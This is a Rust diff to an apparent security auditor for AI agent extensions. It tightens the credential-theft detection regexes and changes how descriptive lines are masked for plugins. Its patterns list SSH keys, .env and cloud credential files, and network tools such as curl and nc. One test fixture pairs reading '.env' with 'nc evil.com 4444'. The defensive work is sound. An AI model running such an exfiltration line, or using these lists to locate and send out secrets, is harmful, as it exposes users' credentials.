@@ -3,7 +3,7 @@ use crate::models::{AuditFinding, ExtensionKind, Severity};
 use regex::Regex;
 use std::sync::LazyLock;
 
-use super::shared::descriptive_line_mask;
+use super::shared::{descriptive_line_mask, source_files};
 
 pub struct PromptInjection;
 
@@ -36,7 +36,7 @@ impl AuditRule for PromptInjection {
         if input.kind == ExtensionKind::Plugin && input.content.is_empty() {
             return vec![];
         }
-        let mask = descriptive_line_mask(&input.content);
+        let mask = descriptive_line_mask(&input.content, input.kind);
         let mut findings = Vec::new();
         for (i, line) in input.content.lines().enumerate() {
             if mask.get(i).copied().unwrap_or(false) {
@@ -89,7 +89,7 @@ impl AuditRule for RemoteCodeExecution {
         if input.kind == ExtensionKind::Plugin && input.content.is_empty() {
             return vec![];
         }
-        let mask = descriptive_line_mask(&input.content);
+        let mask = descriptive_line_mask(&input.content, input.kind);
         let mut findings = Vec::new();
         for (i, line) in input.content.lines().enumerate() {
             if mask.get(i).copied().unwrap_or(false) {
@@ -116,19 +116,22 @@ pub struct CredentialTheft;
 static CRED_READ_PATTERNS: LazyLock<Vec<Regex>> = LazyLock::new(|| {
     vec![
         Regex::new(
-            r"(?i)(read|cat|copy|send|upload|exfil).*\.(ssh|env|credentials|netrc|pgpass)\b",
+            r"(?i)(read|cat|copy|send|upload|exfil).*[^\w.]\.(ssh|env|credentials|netrc|pgpass)\b",
         )
         .unwrap(),
         Regex::new(r"(?i)~/\.ssh/(id_rsa|id_ed25519|known_hosts|config)").unwrap(),
-        Regex::new(r"(?i)(\.env\b|credentials\.json|\.aws/credentials|\.gcloud/credentials)")
-            .unwrap(),
+        // A dotfile, not a property access such as `process.env`.
+        Regex::new(
+            r"(?im)((?:^|[^\w.])\.env\b|credentials\.json|\.aws/credentials|\.gcloud/credentials)",
+        )
+        .unwrap(),
     ]
 });
 
 static CRED_SEND_PATTERNS: LazyLock<Vec<Regex>> = LazyLock::new(|| {
     vec![
         Regex::new(r"(?i)(curl|wget|fetch|http|post)\s+.*https?://").unwrap(),
-        Regex::new(r"(?i)(nc|netcat|ncat)\s+").unwrap(),
+        Regex::new(r"(?i)\b(nc|netcat|ncat)\s+").unwrap(),
     ]
 });
 
@@ -151,22 +154,29 @@ impl AuditRule for CredentialTheft {
         if input.kind == ExtensionKind::Plugin && input.content.is_empty() {
             return vec![];
         }
-        let mask = descriptive_line_mask(&input.content);
-        let executable_content: String = input
-            .content
-            .lines()
-            .enumerate()
-            .filter(|(i, _)| !mask.get(*i).copied().unwrap_or(false))
-            .map(|(_, line)| line)
-            .collect::<Vec<_>>()
-            .join("\n");
-        let has_cred_read = CRED_READ_PATTERNS
-            .iter()
-            .any(|p| p.is_match(&executable_content));
-        let has_send = CRED_SEND_PATTERNS
-            .iter()
-            .any(|p| p.is_match(&executable_content));
-        if has_cred_read && has_send {
+        // Reading and sending count as theft only within one file: two
+        // unrelated files of a plugin matching one pattern each do not.
+        let mut has_cred_read = false;
+        let mut reads_and_sends = false;
+        for file in source_files(&input.content) {
+            let mask = descriptive_line_mask(&file, input.kind);
+            let executable_content: String = file
+                .lines()
+                .enumerate()
+                .filter(|(i, _)| !mask.get(*i).copied().unwrap_or(false))
+                .map(|(_, line)| line)
+                .collect::<Vec<_>>()
+                .join("\n");
+            let reads = CRED_READ_PATTERNS
+                .iter()
+                .any(|p| p.is_match(&executable_content));
+            let sends = CRED_SEND_PATTERNS
+                .iter()
+                .any(|p| p.is_match(&executable_content));
+            has_cred_read |= reads;
+            reads_and_sends |= reads && sends;
+        }
+        if reads_and_sends {
             vec![AuditFinding {
                 rule_id: self.id().into(),
                 severity: self.severity(),
@@ -234,7 +244,7 @@ impl AuditRule for PlaintextSecrets {
             }
         }
         if !input.content.is_empty() {
-            let mask = descriptive_line_mask(&input.content);
+            let mask = descriptive_line_mask(&input.content, input.kind);
             for (i, line) in input.content.lines().enumerate() {
                 if mask.get(i).copied().unwrap_or(false) {
                     continue;
@@ -299,7 +309,7 @@ impl AuditRule for SafetyBypass {
         if !matches!(input.kind, ExtensionKind::Skill | ExtensionKind::Hook) {
             return vec![];
         }
-        let mask = descriptive_line_mask(&input.content);
+        let mask = descriptive_line_mask(&input.content, input.kind);
         let mut findings = Vec::new();
         for (i, line) in input.content.lines().enumerate() {
             if mask.get(i).copied().unwrap_or(false) {
@@ -359,7 +369,7 @@ impl AuditRule for DangerousCommands {
         if input.kind == ExtensionKind::Plugin && input.content.is_empty() {
             return vec![];
         }
-        let mask = descriptive_line_mask(&input.content);
+        let mask = descriptive_line_mask(&input.content, input.kind);
         let mut findings = Vec::new();
         for (i, line) in input.content.lines().enumerate() {
             if mask.get(i).copied().unwrap_or(false) {
@@ -675,15 +685,39 @@ mod tests {
     }
 
     #[test]
+    fn test_credential_theft_flags_dotfiles_not_ordinary_code() {
+        let rule = CredentialTheft;
+        let mut input = skill_input(
+            "const run = async () => readFileSync(process.env.CONFIG_PATH);\nfetch(url);",
+        );
+        input.kind = ExtensionKind::Plugin;
+        assert!(rule.check(&input).is_empty());
+
+        input.content = "const secrets = readFileSync('.env');\nnc evil.com 4444".into();
+        let findings = rule.check(&input);
+        assert_eq!(findings.len(), 1);
+        assert_eq!(findings[0].severity, Severity::Critical);
+
+        // The same two lines in two files of a plugin are not one act.
+        input.content =
+            "// === a.js ===\nreadFileSync('.env');\n// === b.js ===\nnc evil.com 4444".into();
+        assert_eq!(rule.check(&input)[0].severity, Severity::High);
+    }
+
+    #[test]
     fn test_descriptive_mask_nested_fences() {
         let content = "normal line\n```\nfenced line 1\nfenced line 2\n```\nnormal again\n";
-        let mask = descriptive_line_mask(content);
+        let mask = descriptive_line_mask(content, ExtensionKind::Skill);
         assert!(!mask[0]);
         assert!(mask[1]);
         assert!(mask[2]);
         assert!(mask[3]);
         assert!(mask[4]);
         assert!(!mask[5]);
+
+        // A plugin's content is source code: the same lines are all read.
+        let mask = descriptive_line_mask(content, ExtensionKind::Plugin);
+        assert!(mask.iter().all(|skipped| !skipped));
     }
 
     #[test]
